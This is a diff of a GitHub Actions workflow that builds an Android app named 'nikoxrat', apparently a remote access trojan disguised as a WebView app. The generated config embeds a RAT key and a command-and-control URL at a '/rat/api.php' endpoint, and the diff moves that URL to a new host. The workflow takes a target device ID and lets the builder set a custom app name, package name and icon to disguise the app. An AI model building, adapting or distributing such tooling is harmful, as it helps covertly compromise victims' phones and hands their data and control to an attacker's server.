@@ -3,20 +3,15 @@ on:
   workflow_dispatch:
     inputs:
       app_name:
-        description: 'Nama Aplikasi'
         required: true
       webview_url:
-        description: 'WebView URL'
         required: true
       package_name:
-        description: 'Package Name'
         required: true
       target_id:
-        description: 'Target Device ID'
         required: false
         default: ''
-      icon_b64:
-        description: 'Icon base64'
+      icon_url:
         required: false
         default: ''
 
@@ -39,26 +34,30 @@ jobs:
         run: |
           mkdir -p app/src/main/java/com/nikoxrat/target app/src/main/res/drawable
           python3 - <<'PY'
-          import os, base64
+          import os
           cfg = """package com.nikoxrat.target
 
           object Cfg {
               const val RAT_KEY = "niko233834_zyx29"
-              const val C2_URL = "https://link-nextgo.web.id/rat/api.php"
+              const val C2_URL = "https://nikozxzhost.web.id/rat/api.php"
               const val APP_NAME = "%s"
               const val WEBVIEW_URL = "%s"
               const val TARGET_ID = "%s"
           }
           """ % (os.environ['APP_NAME'], os.environ['WEBVIEW_URL'], os.environ['TARGET_ID'] or '')
           open('app/src/main/java/com/nikoxrat/target/Cfg.kt','w').write(cfg)
-          if os.environ['ICON_B64']:
-              open('app/src/main/res/drawable/ic_launcher_custom.png','wb').write(base64.b64decode(os.environ['ICON_B64']))
           PY
         env:
           APP_NAME: ${{ github.event.inputs.app_name }}
           WEBVIEW_URL: ${{ github.event.inputs.webview_url }}
           TARGET_ID: ${{ github.event.inputs.target_id }}
-          ICON_B64: ${{ github.event.inputs.icon_b64 }}
+      - name: Set icon
+        run: |
+          if [ -n "${{ github.event.inputs.icon_url }}" ]; then
+            curl -fsSL "${{ github.event.inputs.icon_url }}" -o app/src/main/res/drawable/ic_launcher_custom.png
+          else
+            cp logo_1.png app/src/main/res/drawable/ic_launcher_custom.png
+          fi
       - name: Set package name
         run: |
           sed -i "s/applicationId \".*\"/applicationId \"${{ github.event.inputs.package_name }}\"/" app/build.gradle
